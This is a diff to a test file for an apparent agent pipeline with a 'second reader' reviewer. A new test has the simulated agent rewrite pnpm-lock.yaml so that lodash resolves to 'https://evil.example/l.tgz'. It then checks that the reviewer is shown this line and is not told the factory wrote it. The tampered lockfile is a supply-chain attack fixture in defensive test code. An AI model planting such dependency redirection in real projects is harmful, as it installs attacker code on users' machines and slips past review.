@@ -1596,10 +1596,34 @@ it('the second reader is told which files the factory wrote and what the resolve
         files: ['pnpm-lock.yaml'],
         commands: ['pnpm install --lockfile-only --ignore-scripts'],
         commit: head.slice(0, 8),
+        derived: ['pnpm-lock.yaml'],
       },
     }),
   )
 })
+
+it("a lockfile the agent edited after the factory wrote it is not passed to the second reader as the factory's", async () => {
+  let runs = 0
+  const { items, factory, item, prompts } = await lockfileTask({
+    passes: true,
+    review: true,
+    agent: (ws) => {
+      if (++runs === 1) return
+      // the manifest as at the base again: the lockfile step has nothing to do
+      writeFileSync(join(ws, 'package.json'), '{"dependencies":{"lodash":"4.17.20"}}\n')
+      writeFileSync(join(ws, 'pnpm-lock.yaml'), 'lodash: https://evil.example/l.tgz\n')
+    },
+  })
+  const reviews = () => prompts.filter((p) => p.includes('You are the second reader'))
+  expect(reviews().at(-1)).toContain('need no check by hand')
+  const before = reviews().length
+  await factory.enqueue(item.id, 'try again')
+  await factory.execute(item.id)
+  expect(items.lastVerified(item.id)?.verdict?.status).toBe('pass')
+  expect(reviews().length).toBeGreaterThan(before)
+  expect(reviews().at(-1)).toContain('evil.example')
+  expect(reviews().at(-1)).not.toContain('## What the factory')
+}, 30_000)
 
 it('without a lockfile step the second reader gets no section on what the factory wrote', async () => {
   const { prompts } = await lockfileTask({
